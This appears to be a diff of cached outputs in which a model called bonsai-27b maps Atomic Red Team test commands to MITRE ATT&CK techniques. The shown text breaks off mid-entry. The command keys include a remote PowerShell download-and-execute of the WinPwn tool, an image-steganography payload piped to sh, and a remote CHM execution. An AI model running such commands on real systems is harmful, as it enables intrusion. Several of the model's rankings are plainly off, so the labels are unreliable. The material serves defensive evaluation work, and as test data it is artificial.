+ "[\"bonsai-27b\", \"cat \\\"#{script}\\\" | base64 | xxd -p | sed 's/../& /g' | xargs -n1 | xxd -r -p | cat \\\"#{image}\\\" - > \\\"#{evil_image}\\\"; strings \\\"#{evil_image}\\\" | tail -n 1 | base64 -d | sh\", [\"T1552.004\", \"T1217\", \"T1686\", \"T1569.003\", \"T1567.004\", \"T1003.008\", \"T1546.004\", \"T1069.001\"]]": [
+  {
+   "confidence": 0.95,
+   "name": "Unix Shell Configuration Modification",
+   "rationale": "The command executes a shell script via `sh` after decoding and manipulating files, which aligns with modifying or leveraging Unix shell configuration to execute malicious code.",
+   "source": "llm",
+   "technique_id": "T1546.004"
+  },
+  {
+   "confidence": 0.4,
+   "name": "Systemctl",
+   "rationale": "While the command uses system utilities, it does not directly interact with `systemctl` or service management, making this a weak fit.",
+   "source": "llm",
+   "technique_id": "T1569.003"
+  },
+  {
+   "confidence": 0.3,
+   "name": "/etc/passwd and /etc/shadow",
+   "rationale": "The command does not explicitly target `/etc/passwd` or `/etc/shadow`, so this technique is unlikely.",
+   "source": "llm",
+   "technique_id": "T1003.008"
+  },
+  {
+   "confidence": 0.2,
+   "name": "Private Keys",
+   "rationale": "No interaction with private keys is evident in the command.",
+   "source": "llm",
+   "technique_id": "T1552.004"
+  },
+  {
+   "confidence": 0.1,
+   "name": "Browser Information Discovery",
+   "rationale": "The command does not involve browser information discovery.",
+   "source": "llm",
+   "technique_id": "T1217"
+  },
+  {
+   "confidence": 0.1,
+   "name": "Disable or Modify System Firewall",
+   "rationale": "No firewall modification or disabling is observed.",
+   "source": "llm",
+   "technique_id": "T1686"
+  },
+  {
+   "confidence": 0.1,
+   "name": "Exfiltration Over Webhook",
+   "rationale": "The command does not exfiltrate data over a webhook.",
+   "source": "llm",
+   "technique_id": "T1567.004"
+  },
+  {
+   "confidence": 0.1,
+   "name": "Local Groups",
+   "rationale": "No local group enumeration or modification is present.",
+   "source": "llm",
+   "technique_id": "T1069.001"
+  }
+ ],
+ "[\"bonsai-27b\", \"copy \\\"#{filename}\\\" %TEMP%\\\\hello.js\\n#{jscpath}\\\\#{jscname} %TEMP%\\\\hello.js\", [\"T1027.002\", \"T1105\", \"T1546.004\", \"T1036.003\", \"T1218.007\", \"T1047\", \"T1140\", \"T1137.006\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.95,
+    "name": "Ingress Tool Transfer",
+    "rationale": "The command explicitly copies a file to the temporary directory and executes it, which is the hallmark of Ingress Tool Transfer where an attacker downloads or transfers malicious tools to the target system for execution.",
+    "source": "llm",
+    "technique_id": "T1105"
+   },
+   {
+    "confidence": 0.45,
+    "name": "Deobfuscate/Decode Files or Information",
+    "rationale": "The use of a JavaScript engine (jscpath/jscname) to execute a .js file suggests the payload may be obfuscated or encoded, requiring deobfuscation before execution, though this is less certain than the transfer itself.",
+    "source": "llm",
+    "technique_id": "T1140"
+   },
+   {
+    "confidence": 0.25,
+    "name": "Rename Legitimate Utilities",
+    "rationale": "The command references a specific JavaScript engine path and name, which could imply the use of a legitimate utility (like JScript) for execution, but the primary action is file transfer and execution rather than renaming.",
+    "source": "llm",
+    "technique_id": "T1036.003"
+   },
+   {
+    "confidence": 0.15,
+    "name": "Software Packing",
+    "rationale": "While the file is being copied and executed, there is no explicit evidence of packing or compression in the command itself, making this a low-confidence guess.",
+    "source": "llm",
+    "technique_id": "T1027.002"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Unix Shell Configuration Modification",
+    "rationale": "This technique involves modifying Unix shell configurations, which is irrelevant to a Windows-based command using a JavaScript engine.",
+    "source": "llm",
+    "technique_id": "T1546.004"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Msiexec",
+    "rationale": "This technique involves using Msiexec for execution, but the command uses a JavaScript engine, not Msiexec.",
+    "source": "llm",
+    "technique_id": "T1218.007"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Windows Management Instrumentation",
+    "rationale": "This technique involves using Windows Management Instrumentation (WMI), which is not present in the command.",
+    "source": "llm",
+    "technique_id": "T1047"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Add-ins",
+    "rationale": "This technique involves adding browser add-ins, which is unrelated to executing a JavaScript file from the temporary directory.",
+    "source": "llm",
+    "technique_id": "T1137.006"
+   }
+  ],
+  "raw": "{\n  \"ranked\": [\n    {\n      \"technique_id\": \"T1105\",\n      \"confidence\": 0.95,\n      \"rationale\": \"The command explicitly copies a file to the temporary directory and executes it, which is the hallmark of Ingress Tool Transfer where an attacker downloads or transfers malicious tools to the target system for execution.\"\n    },\n    {\n      \"technique_id\": \"T1140\",\n      \"confidence\": 0.45,\n      \"rationale\": \"The use of a JavaScript engine (jscpath/jscname) to execute a .js file suggests the payload may be obfuscated or encoded, requiring deobfuscation before execution, though this is less certain than the transfer itself.\"\n    },\n    {\n      \"technique_id\": \"T1036.003\",\n      \"confidence\": 0.25,\n      \"rationale\": \"The command references a specific JavaScript engine path and name, which could imply the use of a legitimate utility (like JScript) for execution, but the primary action is file transfer and execution rather than renaming.\"\n    },\n    {\n      \"technique_id\": \"T1027.002\",\n      \"confidence\": 0.15,\n      \"rationale\": \"While the file is being copied and executed, there is no explicit evidence of packing or compression in the command itself, making this a low-confidence guess.\"\n    },\n    {\n      \"technique_id\": \"T1546.004\",\n      \"confidence\": 0.1,\n      \"rationale\": \"This technique involves modifying Unix shell configurations, which is irrelevant to a Windows-based command using a JavaScript engine.\"\n    },\n    {\n      \"technique_id\": \"T1218.007\",\n      \"confidence\": 0.1,\n      \"rationale\": \"This technique involves using Msiexec for execution, but the command uses a JavaScript engine, not Msiexec.\"\n    },\n    {\n      \"technique_id\": \"T1047\",\n      \"confidence\": 0.1,\n      \"rationale\": \"This technique involves using Windows Management Instrumentation (WMI), which is not present in the command.\"\n    },\n    {\n      \"technique_id\": \"T1137.006\",\n      \"confidence\": 0.1,\n      \"rationale\": \"This technique involves adding browser add-ins, which is unrelated to executing a JavaScript file from the temporary directory.\"\n    }\n  ]\n}"
+ },
+ "[\"bonsai-27b\", \"docker build -t t1046 $PathToAtomicsFolder/T1046/src/\\ndocker run --name t1046_container --rm -d -t t1046\\ndocker exec t1046_container /scan.sh\", [\"T1083\", \"T1087.001\", \"T1036.004\", \"T1115\", \"T1053.002\", \"T1056.001\", \"T1048.003\", \"T1071.004\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.9,
+    "name": "File and Directory Discovery",
+    "rationale": "The command explicitly references a path to a source folder and executes a script named /scan.sh, strongly indicating file and directory discovery or scanning activity.",
+    "source": "llm",
+    "technique_id": "T1083"
+   },
+   {
+    "confidence": 0.4,
+    "name": "At",
+    "rationale": "The use of docker run with -d and -t suggests scheduling or persistent execution of a containerized task, aligning with scheduled task execution.",
+    "source": "llm",
+    "technique_id": "T1053.002"
+   },
+   {
+    "confidence": 0.3,
+    "name": "Masquerade Task or Service",
+    "rationale": "The container is named t1046_container and built from a specific source, potentially masquerading as a legitimate task or service.",
+    "source": "llm",
+    "technique_id": "T1036.004"
+   },
+   {
+    "confidence": 0.2,
+    "name": "Local Account",
+    "rationale": "No direct evidence of local account discovery is present in the command.",
+    "source": "llm",
+    "technique_id": "T1087.001"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Clipboard Data",
+    "rationale": "No interaction with clipboard data is indicated.",
+    "source": "llm",
+    "technique_id": "T1115"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Keylogging",
+    "rationale": "No keylogging activity is suggested by the command.",
+    "source": "llm",
+    "technique_id": "T1056.001"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Exfiltration Over Unencrypted Non-C2 Protocol",
+    "rationale": "No exfiltration over unencrypted protocols is evident.",
+    "source": "llm",
+    "technique_id": "T1048.003"
+   },
+   {
+    "confidence": 0.1,
+    "name": "DNS",
+    "rationale": "No DNS-based C2 or discovery is indicated.",
+    "source": "llm",
+    "technique_id": "T1071.004"
+   }
+  ],
+  "raw": "{\"ranked\":[{\"technique_id\":\"T1083\",\"confidence\":0.9,\"rationale\":\"The command explicitly references a path to a source folder and executes a script named /scan.sh, strongly indicating file and directory discovery or scanning activity.\"},{\"technique_id\":\"T1053.002\",\"confidence\":0.4,\"rationale\":\"The use of docker run with -d and -t suggests scheduling or persistent execution of a containerized task, aligning with scheduled task execution.\"},{\"technique_id\":\"T1036.004\",\"confidence\":0.3,\"rationale\":\"The container is named t1046_container and built from a specific source, potentially masquerading as a legitimate task or service.\"},{\"technique_id\":\"T1087.001\",\"confidence\":0.2,\"rationale\":\"No direct evidence of local account discovery is present in the command.\"},{\"technique_id\":\"T1115\",\"confidence\":0.1,\"rationale\":\"No interaction with clipboard data is indicated.\"},{\"technique_id\":\"T1056.001\",\"confidence\":0.1,\"rationale\":\"No keylogging activity is suggested by the command.\"},{\"technique_id\":\"T1048.003\",\"confidence\":0.1,\"rationale\":\"No exfiltration over unencrypted protocols is evident.\"},{\"technique_id\":\"T1071.004\",\"confidence\":0.1,\"rationale\":\"No DNS-based C2 or discovery is indicated.\"}]}"
+ },
+ "[\"bonsai-27b\", \"docker build -t t1609  $PathtoAtomicsFolder/T1609/src/ \\ndocker run --name t1609_container --rm -itd t1609 bash /tmp/script.sh\\ndocker exec -i t1609_container bash -c \\\"cat /tmp/output.txt\\\"\", [\"T1110.001\", \"T1053.002\", \"T1056.001\", \"T1078.003\", \"T1546.004\", \"T1083\", \"T1087.001\", \"T1048.003\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.9,
+    "name": "At",
+    "rationale": "The command sequence builds and runs a container to execute a script, aligning with scheduled task execution via At.",
+    "source": "llm",
+    "technique_id": "T1053.002"
+   },
+   {
+    "confidence": 0.6,
+    "name": "File and Directory Discovery",
+    "rationale": "The use of 'cat' to read a file suggests file discovery or collection, though less direct than execution.",
+    "source": "llm",
+    "technique_id": "T1083"
+   },
+   {
+    "confidence": 0.4,
+    "name": "Exfiltration Over Unencrypted Non-C2 Protocol",
+    "rationale": "Reading output from a container could imply exfiltration over an unencrypted protocol, but context is weak.",
+    "source": "llm",
+    "technique_id": "T1048.003"
+   },
+   {
+    "confidence": 0.3,
+    "name": "Unix Shell Configuration Modification",
+    "rationale": "Modifying Unix shell configuration is not directly evidenced by the commands.",
+    "source": "llm",
+    "technique_id": "T1546.004"
+   },
+   {
+    "confidence": 0.2,
+    "name": "Local Accounts",
+    "rationale": "Local account usage is implied by running as a user, but not explicitly shown.",
+    "source": "llm",
+    "technique_id": "T1078.003"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Local Account",
+    "rationale": "Local account discovery is not directly supported by the commands.",
+    "source": "llm",
+    "technique_id": "T1087.001"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Password Guessing",
+    "rationale": "Password guessing is not indicated by the observed commands.",
+    "source": "llm",
+    "technique_id": "T1110.001"
+   },
+   {
+    "confidence": 0.0,
+    "name": "Keylogging",
+    "rationale": "Keylogging is not suggested by the commands.",
+    "source": "llm",
+    "technique_id": "T1056.001"
+   }
+  ],
+  "raw": "{\n  \"ranked\": [\n    {\n      \"technique_id\": \"T1053.002\",\n      \"confidence\": 0.9,\n      \"rationale\": \"The command sequence builds and runs a container to execute a script, aligning with scheduled task execution via At.\"\n    },\n    {\n      \"technique_id\": \"T1083\",\n      \"confidence\": 0.6,\n      \"rationale\": \"The use of 'cat' to read a file suggests file discovery or collection, though less direct than execution.\"\n    },\n    {\n      \"technique_id\": \"T1048.003\",\n      \"confidence\": 0.4,\n      \"rationale\": \"Reading output from a container could imply exfiltration over an unencrypted protocol, but context is weak.\"\n    },\n    {\n      \"technique_id\": \"T1546.004\",\n      \"confidence\": 0.3,\n      \"rationale\": \"Modifying Unix shell configuration is not directly evidenced by the commands.\"\n    },\n    {\n      \"technique_id\": \"T1078.003\",\n      \"confidence\": 0.2,\n      \"rationale\": \"Local account usage is implied by running as a user, but not explicitly shown.\"\n    },\n    {\n      \"technique_id\": \"T1087.001\",\n      \"confidence\": 0.1,\n      \"rationale\": \"Local account discovery is not directly supported by the commands.\"\n    },\n    {\n      \"technique_id\": \"T1110.001\",\n      \"confidence\": 0.05,\n      \"rationale\": \"Password guessing is not indicated by the observed commands.\"\n    },\n    {\n      \"technique_id\": \"T1056.001\",\n      \"confidence\": 0.0,\n      \"rationale\": \"Keylogging is not suggested by the commands.\"\n    }\n  ]\n}"
+ },
+ "[\"bonsai-27b\", \"export ART='echo \\\"Atomic Red Team was here... T1059.004\\\"'\\necho $ART |/bin/sh\", [\"T1552.001\", \"T1552.003\", \"T1220\", \"T1685.002\", \"T1556.003\", \"T1059.004\", \"T1548.003\", \"T1047\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.98,
+    "name": "Unix Shell",
+    "rationale": "The command explicitly invokes /bin/sh to execute a string, which is the defining behavior of Unix Shell execution.",
+    "source": "llm",
+    "technique_id": "T1059.004"
+   },
+   {
+    "confidence": 0.15,
+    "name": "Shell History",
+    "rationale": "While the command uses shell variables, it does not directly access or manipulate shell history files.",
+    "source": "llm",
+    "technique_id": "T1552.003"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Credentials In Files",
+    "rationale": "No credentials are being read from or written to files.",
+    "source": "llm",
+    "technique_id": "T1552.001"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Pluggable Authentication Modules",
+    "rationale": "No interaction with PAM modules or authentication mechanisms is observed.",
+    "source": "llm",
+    "technique_id": "T1556.003"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Sudo and Sudo Caching",
+    "rationale": "No sudo commands or privilege escalation attempts are present.",
+    "source": "llm",
+    "technique_id": "T1548.003"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Disable or Modify Cloud Log",
+    "rationale": "No cloud logging infrastructure is being targeted or modified.",
+    "source": "llm",
+    "technique_id": "T1685.002"
+   },
+   {
+    "confidence": 0.05,
+    "name": "XSL Script Processing",
+    "rationale": "No XSL processing or XML-based script execution is occurring.",
+    "source": "llm",
+    "technique_id": "T1220"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Windows Management Instrumentation",
+    "rationale": "No Windows Management Instrumentation is involved in this Unix command.",
+    "source": "llm",
+    "technique_id": "T1047"
+   }
+  ],
+  "raw": "{\"ranked\":[{\"technique_id\":\"T1059.004\",\"confidence\":0.98,\"rationale\":\"The command explicitly invokes /bin/sh to execute a string, which is the defining behavior of Unix Shell execution.\"},{\"technique_id\":\"T1552.003\",\"confidence\":0.15,\"rationale\":\"While the command uses shell variables, it does not directly access or manipulate shell history files.\"},{\"technique_id\":\"T1552.001\",\"confidence\":0.1,\"rationale\":\"No credentials are being read from or written to files.\"},{\"technique_id\":\"T1556.003\",\"confidence\":0.05,\"rationale\":\"No interaction with PAM modules or authentication mechanisms is observed.\"},{\"technique_id\":\"T1548.003\",\"confidence\":0.05,\"rationale\":\"No sudo commands or privilege escalation attempts are present.\"},{\"technique_id\":\"T1685.002\",\"confidence\":0.05,\"rationale\":\"No cloud logging infrastructure is being targeted or modified.\"},{\"technique_id\":\"T1220\",\"confidence\":0.05,\"rationale\":\"No XSL processing or XML-based script execution is occurring.\"},{\"technique_id\":\"T1047\",\"confidence\":0.05,\"rationale\":\"No Windows Management Instrumentation is involved in this Unix command.\"}]}"
+ },
+ "[\"bonsai-27b\", \"hh.exe #{remote_chm_file}\", [\"T1082\", \"T1685\", \"T1222.002\", \"T1055\", \"T1202\", \"T1218.001\", \"T1553.005\", \"T1546.001\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.95,
+    "name": "Compiled HTML File",
+    "rationale": "The command explicitly executes a .chm file, which is the primary indicator for Compiled HTML File execution.",
+    "source": "llm",
+    "technique_id": "T1218.001"
+   },
+   {
+    "confidence": 0.85,
+    "name": "Indirect Command Execution",
+    "rationale": "Executing a file via a specific binary (hh.exe) to run content from a file path aligns with Indirect Command Execution.",
+    "source": "llm",
+    "technique_id": "T1202"
+   },
+   {
+    "confidence": 0.4,
+    "name": "Change Default File Association",
+    "rationale": "While related to file associations, the command shows direct execution rather than a modification of default associations.",
+    "source": "llm",
+    "technique_id": "T1546.001"
+   },
+   {
+    "confidence": 0.3,
+    "name": "Mark-of-the-Web Bypass",
+    "rationale": "Mark-of-the-Web bypass is often used with HTML/CHM files, but the command itself does not show the bypass mechanism.",
+    "source": "llm",
+    "technique_id": "T1553.005"
+   },
+   {
+    "confidence": 0.2,
+    "name": "Process Injection",
+    "rationale": "Process injection is not indicated by the command syntax, which is a standard file execution.",
+    "source": "llm",
+    "technique_id": "T1055"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Disable or Modify Tools",
+    "rationale": "There is no evidence of disabling or modifying security tools in this command.",
+    "source": "llm",
+    "technique_id": "T1685"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Linux and Mac Permissions",
+    "rationale": "This technique is specific to Linux/Mac permissions and is irrelevant to a Windows .chm file execution.",
+    "source": "llm",
+    "technique_id": "T1222.002"
+   },
+   {
+    "confidence": 0.05,
+    "name": "System Information Discovery",
+    "rationale": "System Information Discovery is not the primary action of executing a CHM file.",
+    "source": "llm",
+    "technique_id": "T1082"
+   }
+  ],
+  "raw": "{\n  \"ranked\": [\n    {\n      \"technique_id\": \"T1218.001\",\n      \"confidence\": 0.95,\n      \"rationale\": \"The command explicitly executes a .chm file, which is the primary indicator for Compiled HTML File execution.\"\n    },\n    {\n      \"technique_id\": \"T1202\",\n      \"confidence\": 0.85,\n      \"rationale\": \"Executing a file via a specific binary (hh.exe) to run content from a file path aligns with Indirect Command Execution.\"\n    },\n    {\n      \"technique_id\": \"T1546.001\",\n      \"confidence\": 0.4,\n      \"rationale\": \"While related to file associations, the command shows direct execution rather than a modification of default associations.\"\n    },\n    {\n      \"technique_id\": \"T1553.005\",\n      \"confidence\": 0.3,\n      \"rationale\": \"Mark-of-the-Web bypass is often used with HTML/CHM files, but the command itself does not show the bypass mechanism.\"\n    },\n    {\n      \"technique_id\": \"T1055\",\n      \"confidence\": 0.2,\n      \"rationale\": \"Process injection is not indicated by the command syntax, which is a standard file execution.\"\n    },\n    {\n      \"technique_id\": \"T1685\",\n      \"confidence\": 0.1,\n      \"rationale\": \"There is no evidence of disabling or modifying security tools in this command.\"\n    },\n    {\n      \"technique_id\": \"T1222.002\",\n      \"confidence\": 0.05,\n      \"rationale\": \"This technique is specific to Linux/Mac permissions and is irrelevant to a Windows .chm file execution.\"\n    },\n    {\n      \"technique_id\": \"T1082\",\n      \"confidence\": 0.05,\n      \"rationale\": \"System Information Discovery is not the primary action of executing a CHM file.\"\n    }\n  ]\n}"
+ },
+ "[\"bonsai-27b\", \"iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\\nMS17-10 -noninteractive -consoleoutput\", [\"T1555\", \"T1087.002\", \"T1055.012\", \"T1685.001\", \"T1106\", \"T1056.004\", \"T1134.001\", \"T1095\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.95,
+    "name": "Native API",
+    "rationale": "The command uses PowerShell (iex) to download and execute a script, which is a direct use of a native API/interpreter for execution.",
+    "source": "llm",
+    "technique_id": "T1106"
+   },
+   {
+    "confidence": 0.35,
+    "name": "Process Hollowing",
+    "rationale": "WinPwn.ps1 is a known post-exploitation tool that often involves process injection or hollowing to maintain stealth or escalate privileges.",
+    "source": "llm",
+    "technique_id": "T1055.012"
+   },
+   {
+    "confidence": 0.25,
+    "name": "Token Impersonation/Theft",
+    "rationale": "WinPwn is frequently used to steal or impersonate tokens for privilege escalation or lateral movement.",
+    "source": "llm",
+    "technique_id": "T1134.001"
+   },
+   {
+    "confidence": 0.15,
+    "name": "Credentials from Password Stores",
+    "rationale": "WinPwn can extract credentials from password stores, but the command itself is primarily an execution/download action.",
+    "source": "llm",
+    "technique_id": "T1555"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Domain Account",
+    "rationale": "Domain account discovery is not directly implied by the downloadstring command.",
+    "source": "llm",
+    "technique_id": "T1087.002"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Disable or Modify Windows Event Log",
+    "rationale": "Event log modification is not indicated by the command.",
+    "source": "llm",
+    "technique_id": "T1685.001"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Credential API Hooking",
+    "rationale": "Credential API hooking is not directly suggested by the command.",
+    "source": "llm",
+    "technique_id": "T1056.004"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Non-Application Layer Protocol",
+    "rationale": "Non-application layer protocol is not relevant to this PowerShell command.",
+    "source": "llm",
+    "technique_id": "T1095"
+   }
+  ],
+  "raw": "{\"ranked\":[{\"technique_id\":\"T1106\",\"confidence\":0.95,\"rationale\":\"The command uses PowerShell (iex) to download and execute a script, which is a direct use of a native API/interpreter for execution.\"},{\"technique_id\":\"T1055.012\",\"confidence\":0.35,\"rationale\":\"WinPwn.ps1 is a known post-exploitation tool that often involves process injection or hollowing to maintain stealth or escalate privileges.\"},{\"technique_id\":\"T1134.001\",\"confidence\":0.25,\"rationale\":\"WinPwn is frequently used to steal or impersonate tokens for privilege escalation or lateral movement.\"},{\"technique_id\":\"T1555\",\"confidence\":0.15,\"rationale\":\"WinPwn can extract credentials from password stores, but the command itself is primarily an execution/download action.\"},{\"technique_id\":\"T1087.002\",\"confidence\":0.1,\"rationale\":\"Domain account discovery is not directly implied by the downloadstring command.\"},{\"technique_id\":\"T1685.001\",\"confidence\":0.05,\"rationale\":\"Event log modification is not indicated by the command.\"},{\"technique_id\":\"T1056.004\",\"confidence\":0.05,\"rationale\":\"Credential API hooking is not directly suggested by the command.\"},{\"technique_id\":\"T1095\",\"confidence\":0.05,\"rationale\":\"Non-application layer protocol is not relevant to this PowerShell command.\"}]}"
+ },
+ "[\"bonsai-27b\", \"if [ \\\"$(uname)\\\" = 'FreeBSD' ]; then service -e; else systemctl --type=service; fi;\", [\"T1497.001\", \"T1685.002\", \"T1027\", \"T1046\", \"T1049\", \"T1114.003\", \"T1048.003\", \"T1110.001\"]]": [
+  {
+   "confidence": 0.95,
+   "name": "System Checks",
+   "rationale": "The command explicitly checks the operating system type using 'uname' to determine the appropriate service management command, which is a direct implementation of System Checks.",
+   "source": "llm",
+   "technique_id": "T1497.001"
+  },
+  {
+   "confidence": 0.15,
+   "name": "Network Service Discovery",
+   "rationale": "While service management commands can be part of discovery, the primary action here is OS identification rather than network service enumeration.",
+   "source": "llm",
+   "technique_id": "T1046"
+  },
+  {
+   "confidence": 0.1,
+   "name": "System Network Connections Discovery",
+   "rationale": "No network connection discovery is performed; the command focuses on local system state.",
+   "source": "llm",
+   "technique_id": "T1049"
+  },
+  {
+   "confidence": 0.05,
+   "name": "Obfuscated Files or Information",
+   "rationale": "The command is not obfuscated; it is a straightforward conditional statement.",
+   "source": "llm",
+   "technique_id": "T1027"
+  },
+  {
+   "confidence": 0.0,
+   "name": "Disable or Modify Cloud Log",
+   "rationale": "No cloud log modification or disabling is indicated.",
+   "source": "llm",
+   "technique_id": "T1685.002"
+  },
+  {
+   "confidence": 0.0,
+   "name": "Email Forwarding Rule",
+   "rationale": "No email forwarding rules are involved.",
+   "source": "llm",
+   "technique_id": "T1114.003"
+  },
+  {
+   "confidence": 0.0,
+   "name": "Exfiltration Over Unencrypted Non-C2 Protocol",
+   "rationale": "No exfiltration over unencrypted protocols is present.",
+   "source": "llm",
+   "technique_id": "T1048.003"
+  },
+  {
+   "confidence": 0.0,
+   "name": "Password Guessing",
+   "rationale": "No password guessing activity is observed.",
+   "source": "llm",
+   "technique_id": "T1110.001"
+  }
+ ],
+ "[\"bonsai-27b\", \"launchctl list\", [\"T1105\", \"T1082\", \"T1113\", \"T1070.004\", \"T1222.002\", \"T1489\", \"T1546.010\", \"T1685\"]]": [
+  {
+   "confidence": 0.95,
+   "name": "System Information Discovery",
+   "rationale": "launchctl list enumerates running launchd services, a direct form of system information discovery on macOS.",
+   "source": "llm",
+   "technique_id": "T1082"
+  },
+  {
+   "confidence": 0.35,
+   "name": "Service Stop",
+   "rationale": "Listing services is a precursor to stopping or manipulating them, but the command itself only enumerates.",
+   "source": "llm",
+   "technique_id": "T1489"
+  },
+  {
+   "confidence": 0.2,
+   "name": "Disable or Modify Tools",
+   "rationale": "Could be part of disabling or modifying tools, but no modification is observed.",
+   "source": "llm",
+   "technique_id": "T1685"
+  },
+  {
+   "confidence": 0.1,
+   "name": "Ingress Tool Transfer",
+   "rationale": "No tool transfer is evident in the command.",
+   "source": "llm",
+   "technique_id": "T1105"
+  },
+  {
+   "confidence": 0.05,
+   "name": "Screen Capture",
+   "rationale": "No screen capture activity is implied.",
+   "source": "llm",
+   "technique_id": "T1113"
+  },
+  {
+   "confidence": 0.05,
+   "name": "File Deletion",
+   "rationale": "No file deletion is implied.",
+   "source": "llm",
+   "technique_id": "T1070.004"
+  },
+  {
+   "confidence": 0.05,
+   "name": "Linux and Mac Permissions",
+   "rationale": "No permission changes are implied.",
+   "source": "llm",
+   "technique_id": "T1222.002"
+  },
+  {
+   "confidence": 0.05,
+   "name": "AppInit DLLs",
+   "rationale": "No AppInit DLL manipulation is implied.",
+   "source": "llm",
+   "technique_id": "T1546.010"
+  }
+ ],
+ "[\"bonsai-27b\", \"ls -recurse\\nget-childitem -recurse\\ngci -recurse\", [\"T1555\", \"T1007\", \"T1057\", \"T1082\", \"T1074.001\", \"T1547\", \"T1018\", \"T1049\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.95,
+    "name": "System Information Discovery",
+    "rationale": "The command enumerates the local filesystem hierarchy, which is a direct form of System Information Discovery.",
+    "source": "llm",
+    "technique_id": "T1082"
+   },
+   {
+    "confidence": 0.4,
+    "name": "System Service Discovery",
+    "rationale": "While primarily service discovery, the command may incidentally reveal service-related files or directories.",
+    "source": "llm",
+    "technique_id": "T1007"
+   },
+   {
+    "confidence": 0.3,
+    "name": "Process Discovery",
+    "rationale": "Filesystem traversal can expose process-related paths or artifacts, though it is not a direct process discovery command.",
+    "source": "llm",
+    "technique_id": "T1057"
+   },
+   {
+    "confidence": 0.2,
+    "name": "Remote System Discovery",
+    "rationale": "The command is local in scope and does not target remote systems.",
+    "source": "llm",
+    "technique_id": "T1018"
+   },
+   {
+    "confidence": 0.1,
+    "name": "System Network Connections Discovery",
+    "rationale": "The command does not query network connections or interfaces.",
+    "source": "llm",
+    "technique_id": "T1049"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Credentials from Password Stores",
+    "rationale": "Filesystem enumeration could potentially locate credential stores, but the command itself is not specific to credential access.",
+    "source": "llm",
+    "technique_id": "T1555"
+   },
+   {
+    "confidence": 0.1,
+    "name": "Local Data Staging",
+    "rationale": "While data staging involves file collection, this command is exploratory rather than staging data for exfiltration.",
+    "source": "llm",
+    "technique_id": "T1074.001"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Boot or Logon Autostart Execution",
+    "rationale": "The command does not directly interact with autostart mechanisms or persistence locations.",
+    "source": "llm",
+    "technique_id": "T1547"
+   }
+  ],
+  "raw": "{\"ranked\":[{\"technique_id\":\"T1082\",\"confidence\":0.95,\"rationale\":\"The command enumerates the local filesystem hierarchy, which is a direct form of System Information Discovery.\"},{\"technique_id\":\"T1007\",\"confidence\":0.4,\"rationale\":\"While primarily service discovery, the command may incidentally reveal service-related files or directories.\"},{\"technique_id\":\"T1057\",\"confidence\":0.3,\"rationale\":\"Filesystem traversal can expose process-related paths or artifacts, though it is not a direct process discovery command.\"},{\"technique_id\":\"T1018\",\"confidence\":0.2,\"rationale\":\"The command is local in scope and does not target remote systems.\"},{\"technique_id\":\"T1049\",\"confidence\":0.1,\"rationale\":\"The command does not query network connections or interfaces.\"},{\"technique_id\":\"T1555\",\"confidence\":0.1,\"rationale\":\"Filesystem enumeration could potentially locate credential stores, but the command itself is not specific to credential access.\"},{\"technique_id\":\"T1074.001\",\"confidence\":0.1,\"rationale\":\"While data staging involves file collection, this command is exploratory rather than staging data for exfiltration.\"},{\"technique_id\":\"T1547\",\"confidence\":0.05,\"rationale\":\"The command does not directly interact with autostart mechanisms or persistence locations.\"}]}"
+ },
+ "[\"bonsai-27b\", \"reg query HKCU\\\\Software\\\\SimonTatham\\\\PuTTY\\\\Sessions /t REG_SZ /s\", [\"T1112\", \"T1082\", \"T1222.001\", \"T1218.007\", \"T1047\", \"T1123\", \"T1125\", \"T1119\"]]": {
+  "proposals": [
+   {
+    "confidence": 0.95,
+    "name": "System Information Discovery",
+    "rationale": "The command queries the local registry for PuTTY session data, which is a direct form of system information discovery to gather configuration details.",
+    "source": "llm",
+    "technique_id": "T1082"
+   },
+   {
+    "confidence": 0.15,
+    "name": "Modify Registry",
+    "rationale": "While the command interacts with the registry, it is a read-only query rather than a modification, making this technique a poor fit.",
+    "source": "llm",
+    "technique_id": "T1112"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Windows Permissions",
+    "rationale": "No evidence of permission modification or privilege escalation is present in the command.",
+    "source": "llm",
+    "technique_id": "T1222.001"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Msiexec",
+    "rationale": "The command does not involve Msiexec or any software installation mechanism.",
+    "source": "llm",
+    "technique_id": "T1218.007"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Windows Management Instrumentation",
+    "rationale": "The command uses the reg.exe utility, not Windows Management Instrumentation (WMI).",
+    "source": "llm",
+    "technique_id": "T1047"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Audio Capture",
+    "rationale": "No audio capture functionality is implied by the command.",
+    "source": "llm",
+    "technique_id": "T1123"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Video Capture",
+    "rationale": "No video capture functionality is implied by the command.",
+    "source": "llm",
+    "technique_id": "T1125"
+   },
+   {
+    "confidence": 0.05,
+    "name": "Automated Collection",
